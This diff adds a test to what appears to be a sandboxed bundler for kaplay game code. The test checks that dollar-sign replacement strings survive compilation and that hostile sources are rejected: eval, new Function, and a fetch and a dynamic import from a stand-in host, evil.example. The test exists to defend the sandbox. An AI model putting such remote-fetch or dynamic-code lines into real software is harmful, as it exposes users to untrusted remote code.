@@ -106,3 +106,36 @@ test('wall-clock timeout terminates the isolated child worker cleanly', async ()
     assert.equal(result.code, 'TIMEOUT');
   }
 });
+
+test('dollar replacement patterns survive intact and disallowed runtime APIs are rejected', () => {
+  const withDollars = buildPrivateSourceBundle({
+    ...BASE_REQUEST,
+    source: `
+import kaplay from 'kaplay';
+export default function startGame() {
+  const pattern = "$$ $& $\` $' $1";
+  const k = kaplay({ width: 160, height: 144 });
+  return { k, pattern };
+}
+`,
+  });
+  assert.equal(withDollars.status, 'ready');
+  if (withDollars.status === 'ready') {
+    assert.ok(withDollars.bundle.compiledJs.includes("$$ $& $` $' $1"));
+    assert.equal(verifyPrivateSourceBundle(withDollars.bundle), true);
+  }
+
+  for (const hostile of [
+    `export default function g() { return eval('1+1'); }`,
+    `export default function g() { return new Function('return 1')(); }`,
+    `export default function g() { return fetch('https://evil.example'); }`,
+    `export default function g() { return import('https://evil.example/a.js'); }`,
+  ]) {
+    const res = buildPrivateSourceBundle({ ...BASE_REQUEST, source: hostile });
+    assert.equal(res.status, 'failed', `expected failure for: ${hostile}`);
+    if (res.status === 'failed') {
+      assert.equal(res.code, 'VALIDATION_FAILED');
+    }
+  }
+});
+
